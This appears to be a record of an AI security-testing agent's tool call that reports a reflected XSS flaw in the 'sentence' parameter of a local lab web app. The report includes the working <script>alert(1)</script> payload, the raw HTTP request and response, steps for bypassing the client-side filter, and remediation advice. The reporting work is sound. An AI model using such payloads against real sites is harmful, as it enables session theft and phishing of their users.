@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: directly_call_tool
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"directly_call_tool","directly_call_reason":"上报 sentence 参数反射型 XSS 风险","directly_call_tool_name":"cybersecurity-risk","directly_call_tool_params":{"evidence":"四组单变量对照（POST /generate，均 200）：sentence=abcABC123 → \u003cp\u003eabcABC123\u003c/p\u003e；sentence=\u003cb\u003ex\u003c/b\u003e → \u003cp\u003e\u003cb\u003ex\u003c/b\u003e\u003c/p\u003e；sentence=\"\u003e\u003cx\u003e → \u003cp\u003e\"\u003e\u003cx\u003e\u003c/p\u003e；sentence='\u0026\"\u003cscript\u003ealert(1)\u003c/script\u003e → \u003cp\u003e'\u0026\"\u003cscript\u003ealert(1)\u003c/script\u003e\u003c/p\u003e，标签与关键字符逐字节保留，无转义、无黑名单、无关键字拦截。响应头仅 X-XSS-Protection: 1; mode=block（现代浏览器已废弃）、X-Content-Type-Options、X-Frame-Options，无 CSP。前端 JS 正则 /^[a-zA-Z0-9\\s]+$/ 为唯一防护且只作用于浏览器。","parameter":"sentence (POST /generate)","payload":"number=1\u0026sentence=%27%26%22%3Cscript%3Ealert%281%29%3C%2Fscript%3E","reproduction":"1) GET http://127.0.0.1:4567/ 获取表单，页面 JS 用 /^[a-zA-Z0-9\\s]+$/ 与 max=200 阻止特殊字符。2) 绕过前端：直接 POST /generate，Content-Type: application/x-www-form-urlencoded，body number=1\u0026sentence=\u003cscript\u003ealert(1)\u003c/script\u003e。3) 响应 200，HTML 中回显 \u003cp\u003e\u003cscript\u003ealert(1)\u003c/script\u003e\u003c/p\u003e，脚本会以站点源执行；number=200 可重复渲染 200 次。4) 对照组证明服务端未做任何 HTML 实体编码（\u003c \u003e \" ' \u0026 全部原样）。","request":"POST /generate HTTP/1.1\r\nHost: 127.0.0.1:4567\r\nUser-Agent: Mozilla/5.0\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 57\r\n\r\nnumber=1\u0026sentence=%3Cscript%3Ealert%281%29%3C%2Fscript%3E","response":"HTTP/1.1 200 OK\r\nContent-Type: text/html; charset=utf-8\r\nX-XSS-Protection: 1; mode=block\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nContent-Length: 1766\r\n\r\n\u003c!doctype html\u003e\r\n\u003chtml lang=\"en\"\u003e\r\n...\r\n\u003cdiv class=\"card-body\"\u003e\r\n  \u003cp\u003e\u003cscript\u003ealert(1)\u003c/script\u003e\u003c/p\u003e\r\n  \u003chr\u003e\r\n\u003c/div\u003e\r\n...","severity":"high","solution":"服务端对 sentence 做 HTML 实体转义（如 Rack::Utils.escape_html / ERB 的 \u003c%= h %\u003e）；若必须支持富文本，使用白名单 HTML sanitizer；增加 CSP 头（default-src 'self'）；不使用 X-XSS-Protection 作为防护依赖。","summary":"POST /generate 的 sentence 参数未做任何 HTML 转义直接拼接进 \u003cp\u003e 元素，直接提交含 \u003cscript\u003e、事件属性或标签闭合序列的值均原样返回，构成反射型 XSS。前端 JS 正则 /^[a-zA-Z0-9\\s]+$/ 与 max=200 仅客户端执行，直接 HTTP POST 即可绕过；页面无 CSP，攻击者可窃取会话、实施钓鱼或与同站点其他用户交互打点。","target":"http://127.0.0.1:4567/generate","title":"反射型 XSS（sentence 参数未转义回显） / Reflected XSS in sentence parameter","type":"xss"},"identifier":"report_reflected_xss"}
+```
+
